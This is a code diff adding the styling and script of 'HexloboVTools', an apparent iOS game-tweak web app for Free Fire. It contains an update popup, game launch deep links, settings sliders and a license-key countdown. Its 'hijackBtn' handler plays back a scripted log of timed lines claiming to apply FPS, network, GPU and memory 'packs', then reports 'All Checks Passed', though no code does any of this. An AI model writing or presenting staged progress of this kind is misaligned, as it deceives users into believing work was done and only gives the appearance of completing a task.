+    inset 0 0 18px rgba(174,0,255,.12);
+}
+
+.icon{
+
+  width:68px;
+  height:68px;
+
+  border-radius:50%;
+
+  overflow:hidden;
+
+  flex-shrink:0;
+
+  background:#fff;
+
+  border:3px solid #a855f7;
+
+  box-shadow:
+    0 0 25px rgba(168,85,247,0.9),
+    0 0 60px rgba(168,85,247,0.35);
+}
+
+/* IMAGE */
+.icon img{
+
+  width:100%;
+  height:100%;
+
+  object-fit:cover;
+
+  filter:
+    brightness(1.18)
+    contrast(1.12)
+    saturate(1.1);
+}
+
+/* TITLE */
+.title{
+
+  font-size:28px;
+  font-weight:900;
+
+  line-height:1.1;
+}
+
+.title span{
+
+  color:#d66bff;
+
+  text-shadow:
+    0 0 10px #b700ff;
+}
+
+/* MESSAGE */
+.sub{
+
+  font-size:13px;
+
+  color:#d0d0d0;
+
+  line-height:1.7;
+
+  margin-bottom:20px;
+}
+
+/* CHANGELOG */
+.changelog-box{
+
+  margin-bottom:22px;
+
+  padding:18px;
+
+  border-radius:20px;
+
+  background:
+    rgba(255,255,255,.04);
+
+  border:
+    1px solid rgba(255,255,255,.05);
+}
+
+.changelog-title{
+
+  font-size:14px;
+  font-weight:700;
+
+  margin-bottom:12px;
+
+  color:#efc4ff;
+}
+
+.changelog{
+
+  font-size:13px;
+
+  color:#cfcfcf;
+
+  line-height:1.8;
+}
+
+/* BUTTON */
+.btn-update,
+.btn-channel{
+
+  width:100%;
+  height:54px;
+
+  border:none;
+  border-radius:18px;
+
+  display:flex;
+  justify-content:center;
+  align-items:center;
+
+  text-decoration:none;
+
+  font-size:14px;
+  font-weight:700;
+
+  transition:.3s;
+}
+
+/* UPDATE */
+.btn-update{
+
+  margin-bottom:14px;
+
+  color:white;
+
+  background:
+    linear-gradient(
+      135deg,
+      #7b00ff,
+      #c300ff
+    );
+
+  box-shadow:
+    0 0 25px rgba(174,0,255,.35);
+}
+
+.btn-update:hover{
+
+  transform:scale(1.02);
+
+  box-shadow:
+    0 0 35px rgba(195,0,255,.7);
+}
+
+/* CHANNEL */
+.btn-channel{
+
+  color:white;
+
+  background:
+    rgba(255,255,255,.06);
+
+  border:
+    1px solid rgba(255,255,255,.06);
+}
+
+.btn-channel:hover{
+
+  background:
+    rgba(255,255,255,.1);
+}
+
+/* FOOTER */
+.footer{
+
+  margin-top:18px;
+
+  text-align:center;
+
+  font-size:10px;
+
+  letter-spacing:3px;
+
+  color:#777;
+}
+
+/* TOP */
+.top{
+
+  display:flex;
+  justify-content:space-between;
+  align-items:flex-start;
+
+  margin-bottom:20px;
+}
+
+/* LEFT */
+.top-left{
+
+  display:flex;
+  align-items:center;
+  gap:14px;
+}
+
+</style>
+
+<div class="lxc-overlay">
+
+  <div class="update-box">
+
+   <div class="top">
+
+  <div class="top-left">
+
+    <!-- LOGO -->
+  <div class="icon">
+    <img src="https://i.top4top.io/p_3794nycb80.jpg">
+  </div>
+
+    <div class="title">
+      UPDATE<br>
+      <span>${data.version}</span>
+    </div>
+
+  </div>
+
+</div>
+
+    <div class="sub">
+      ${data.message}
+    </div>
+
+    <div class="changelog-box">
+
+      <div class="changelog-title">
+        CHANGELOG
+      </div>
+
+      <div class="changelog">
+
+        ${
+  typeof data.changelog === "string"
+  ? data.changelog
+      .split("\n")
+      .map(item => "• " + item)
+      .join("<br>")
+  : Array.isArray(data.changelog)
+    ? data.changelog
+        .map(item => "• " + item)
+        .join("<br>")
+    : "No changelog"
+}
+
+      </div>
+
+    </div>
+
+    <a href="${data.update}" class="btn-update">
+      UPDATE NOW
+    </a>
+
+    <a href="${data.whatsapp}" class="btn-update">
+      JOIN WHATSAPP CHANNEL
+    </a>
+
+    <div class="footer">
+      LUXYY CORPORATION
+    </div>
+
+  </div>
+
+</div>
+
+`);
+}
+
+})
+
+.catch(err => console.log(err));
+
+}
+
+checkUpdateSystem();
+
+function generateDeviceId() {
+    const chars = "0123456789abcdef";
+    let hex = "";
+
+    for (let i = 0; i < 16; i++) {
+        hex += chars[Math.floor(Math.random() * chars.length)];
+    }
+
+    return hex;
+}
+
+// Ambil Device ID dari localStorage
+let DEVICE_ID = localStorage.getItem("hexlobo-ios-device-id");
+
+// Kalau belum ada, buat baru lalu simpan
+if (!DEVICE_ID) {
+    DEVICE_ID = generateDeviceId();
+    localStorage.setItem("hexlobo-ios-device-id", DEVICE_ID);
+}
+
+/* BOTTOM NAV */
+
+let currentIndex = 0;
+
+const pages = [
+    "Dashboard",
+    "ToolsX",
+    "SettingsX",
+    "Profile"
+];
+
+function showPage(page, el){
+
+    const newIndex = pages.indexOf(page);
+
+    document.querySelectorAll(".section").forEach((sec,index)=>{
+
+        sec.classList.remove("active","left","right");
+
+        if(index < newIndex){
+            sec.classList.add("left");
+        }else if(index > newIndex){
+            sec.classList.add("right");
+        }
+
+    });
+
+    document.getElementById(page)
+        .classList.add("active");
+
+    document.querySelectorAll(".nav-item")
+        .forEach(nav=>nav.classList.remove("active"));
+
+    if(el){
+    el.classList.add("active");
+}
+
+    currentIndex = newIndex;
+}
+
+function setupSlider(id){
+    const range = document.getElementById(id);
+
+    function update(){
+        const percent =
+            ((range.value - range.min) /
+            (range.max - range.min)) * 100;
+
+        range.style.background =
+            `linear-gradient(
+                90deg,
+                #9333ea 0%,
+                #a855f7 ${percent}%,
+                rgba(255,255,255,0.08) ${percent}%
+            )`;
+    }
+
+    range.addEventListener("input", update);
+    update();
+}
+
+let selectedPackage = "";
+
+document.getElementById("launchFF").onclick = function(){
+    openGamePopup(
+        "Free Fire",
+        "com.dts.freefireth",
+        "1.123.1"
+    );
+};
+
+document.getElementById("launchFFMAX").onclick = function(){
+    openGamePopup(
+        "Free Fire MAX",
+        "com.dts.freefiremax",
+        "2.123.1"
+    );
+};
+
+function openGamePopup(title,pkg,version){
+
+    selectedPackage = pkg;
+    selectedRenderer = "";
+
+    openGLCard.classList.remove("active");
+    vulkanCard.classList.remove("active");
+
+    document.getElementById("popupGameTitle").innerText = title;
+    document.getElementById("popupPackage").innerText = pkg;
+    document.getElementById("popupVersion").innerText = version;
+
+    const banner = document.getElementById("popupBanner");
+
+    if(pkg === "com.dts.freefireth"){
+        banner.style.backgroundImage =
+        "url('https://f.top4top.io/p_39829thux0.jpg')";
+    }else{
+        banner.style.backgroundImage =
+        "url('https://b.top4top.io/p_3982qtfit0.jpg')";
+    }
+
+    document
+    .getElementById("gamePopup")
+    .classList.add("show");
+}
+
+function closeGamePopup(){
+
+    const popup =
+    document.getElementById("gamePopup");
+
+    popup.classList.remove("show");
+}
+
+let selectedRenderer = "";
+
+const openGLCard =
+document.getElementById("openGLCard");
+
+const vulkanCard =
+document.getElementById("vulkanCard");
+
+openGLCard.onclick = function(){
+
+    selectedRenderer = "opengl";
+
+    openGLCard.classList.add("active");
+    vulkanCard.classList.remove("active");
+
+};
+
+vulkanCard.onclick = function(){
+
+    selectedRenderer = "vulkan";
+
+    vulkanCard.classList.add("active");
+    openGLCard.classList.remove("active");
+
+};
+
+/* SLIDER */
+
+const thumb = document.getElementById("launchThumb");
+const wrap = document.getElementById("launchSliderWrap");
+
+let dragging = false;
+let startX = 0;
+
+thumb.addEventListener("touchstart",(e)=>{
+    dragging = true;
+    startX = e.touches[0].clientX;
+});
+
+document.addEventListener("touchmove",(e)=>{
+
+    if(!dragging) return;
+
+    let moveX = e.touches[0].clientX - startX;
+
+    let max =
+    wrap.offsetWidth - thumb.offsetWidth - 6;
+
+    if(moveX < 0) moveX = 0;
+    if(moveX > max) moveX = max;
+
+    thumb.style.left = moveX + "px";
+
+wrap.style.setProperty(
+    "--fill-width",
+    (moveX + thumb.offsetWidth/2) + "px"
+);
+
+});
+
+document.addEventListener("touchend", () => {
+
+    if (!dragging) return;
+
+    dragging = false;
+
+    let max = wrap.offsetWidth - thumb.offsetWidth - 6;
+    let current = parseInt(thumb.style.left || 0);
+
+    if (current >= max - 20) {
+
+        if (selectedPackage === "com.dts.freefireth") {
+            window.location.href = "freefire://";
+        } else if (selectedPackage === "com.dts.freefiremax") {
+            window.location.href = "freefiremax://";
+        }
+
+        document.getElementById("gamePopup").classList.remove("show");
+    }
+
+    thumb.style.left = "0px";
+    wrap.style.setProperty("--fill-width", "0px");
+
+});
+
+/* TAP OUTSIDE CLOSE */
+
+document.getElementById("gamePopup")
+.onclick = function(e){
+
+    if(e.target.id === "gamePopup"){
+        closeGamePopup();
+    }
+
+};
+
+const logs = [
+{ text: "[+] Initializing HexloboVTools Pack Engine", delay: 800 },
+{ text: "[+] Detecting iOS system version", delay: 1000 },
+{ text: "[+] Reading device optimization profile", delay: 1200 },
+{ text: "[+] Preparing runtime environment", delay: 900 },
+{ text: "[+] Loading HexloboVTools configuration modules", delay: 1500 },
+
+{ text: "[+] Applying Pack 1 • System Performance", delay: 1800 },
+{ text: "[✓] Pack 1 • System Performance applied", delay: 900 },
+
+{ text: "[+] Applying Pack 2 • FPS Stabilizer", delay: 1700 },
+{ text: "[✓] Pack 2 • FPS Stabilizer applied", delay: 900 },
+
+{ text: "[+] Applying Pack 3 • Touch Response", delay: 1600 },
+{ text: "[✓] Pack 3 • Touch Response applied", delay: 900 },
+
+{ text: "[+] Applying Pack 4 • Network Optimization", delay: 1700 },
+{ text: "[✓] Pack 4 • Network Optimization applied", delay: 900 },
+
+{ text: "[+] Applying Pack 5 • Low Latency Mode", delay: 1800 },
+{ text: "[✓] Pack 5 • Low Latency Mode applied", delay: 900 },
+
+{ text: "[+] Applying Pack 6 • Memory Optimizer", delay: 1900 },
+{ text: "[✓] Pack 6 • Memory Optimizer applied", delay: 900 },
+
+{ text: "[+] Applying Pack 7 • Gyroscope Calibration", delay: 1700 },
+{ text: "[✓] Pack 7 • Gyroscope Calibration applied", delay: 900 },
+
+{ text: "[+] Applying Pack 8 • Cache Optimization", delay: 1600 },
+{ text: "[✓] Pack 8 • Cache Optimization applied", delay: 900 },
+
+{ text: "[+] Applying Pack 9 • GPU Performance Profile", delay: 1800 },
+{ text: "[✓] Pack 9 • GPU Performance Profile applied", delay: 900 },
+
+{ text: "[+] Applying Pack 10 • Advanced iOS Calibration", delay: 2000 },
+{ text: "[✓] Pack 10 • Advanced iOS Calibration applied", delay: 900 },
+
+{ text: "[+] Synchronizing runtime configuration", delay: 1300 },
+{ text: "[+] Updating framework cache", delay: 1200 },
+{ text: "[+] Optimizing memory allocation", delay: 1700 },
+{ text: "[+] Finalizing runtime environment", delay: 2000 },
+
+{ text: "[✓] HexloboVTools Pack initialized successfully", delay: 1000 }
+];
+
+let i=0;
+
+const log=document.getElementById("scanLog");
+const fill=document.getElementById("progressFill");
+const num=document.getElementById("scanNow");
+
+log.innerHTML="";
+
+async function startLogs(){
+
+    log.innerHTML = "";
+    fill.style.width = "0%";
+    num.innerText = "0";
+
+    for(let i = 0; i < logs.length; i++){
+
+        const line = document.createElement("div");
+        line.textContent = logs[i].text;
+        log.appendChild(line);
+
+        num.innerText = i + 1;
+
+        fill.style.width = ((i + 1) / logs.length * 100) + "%";
+
+        log.scrollTop = log.scrollHeight;
+
+        await new Promise(resolve =>
+            setTimeout(resolve, logs[i].delay)
+        );
+    }
+
+    document.getElementById("scanText").innerText = "All Checks Passed";
+    document.getElementById("hijackBtn").innerText = "COMPLETED";
+}
+
+document.getElementById("hijackBtn").onclick = function(){
+
+    this.disabled = true;
+    this.innerText = "INITIALIZING...";
+
+    // Ubah status
+    document.getElementById("scanText").innerText = "Processing...";
+
+    startLogs();
+};
+
+const toolsPages = [
+    "gameLibrary",
+    "touchTab",
+    "performanceTab",
+    "mouseTab",
+    "displayTab",
+    "networkTab"
+];
+
+let currentToolsIndex = 0;
+
+function showToolsTab(id, el){
+
+    const newIndex = toolsPages.indexOf(id);
+
+    document.querySelectorAll(".tools-page").forEach((page,index)=>{
+
+        page.classList.remove("active","left","right");
+
+        if(index < newIndex){
+            page.classList.add("left");
+        }else if(index > newIndex){
+            page.classList.add("right");
+        }
+
+    });
+
+    const active = document.getElementById(id);
+
+    active.classList.remove("left","right");
+    active.classList.add("active");
+
+    document.querySelectorAll(".tools-tab")
+        .forEach(tab=>tab.classList.remove("active"));
+
+    el.classList.add("active");
+
+    currentToolsIndex = newIndex;
+}
+
+function setupSlide(id){
+
+    const slider = document.getElementById(id);
+
+    function update(){
+
+        const percent =
+        ((slider.value - slider.min) /
+        (slider.max - slider.min)) * 100;
+
+        slider.style.background =
+        `linear-gradient(
+            90deg,
+            #a855f7 0%,
+            #a855f7 ${percent}%,
+            rgba(255,255,255,.08) ${percent}%
+        )`;
+
+    }
+
+    slider.addEventListener("input", update);
+
+    update();
+}
+
+setupSlide("slidingSensitivity");
+setupSlide("slidingPrecision");
+setupSlide("performanceLevel");
+setupSlide("gpuBoost");
+setupSlide("frameStability");
+setupSlide("calibrationSensitivity");
+setupSlide("pointerSpeed");
+setupSlide("trackingSpeed");
+setupSlide("jitterReduction");
+setupSlide("timerClicks");
+setupSlide("mouseSensitivity");
+
+let keyTimer;
+
+function startKeyTimer(expired){
+
+    clearInterval(keyTimer);
+
+    function update(){
+
+        let diff = expired - Date.now();
+
+        if(diff <= 0){
+            document.getElementById("keyTime").textContent = "Expired";
+            clearInterval(keyTimer);
+            return;
+        }
+
+        const days = Math.floor(diff / 86400000);
+        diff %= 86400000;
+
+        const hours = Math.floor(diff / 3600000);
+        diff %= 3600000;
+
+        const minutes = Math.floor(diff / 60000);
+        diff %= 60000;
+
+        const seconds = Math.floor(diff / 1000);
+
+        document.getElementById("keyTime").textContent =
+            `${days}d ${hours}h ${minutes}m ${seconds}s`;
+    }
+
+    update();
+    keyTimer = setInterval(update, 1000);
+}
+</script>
+
+</body>
+</html>
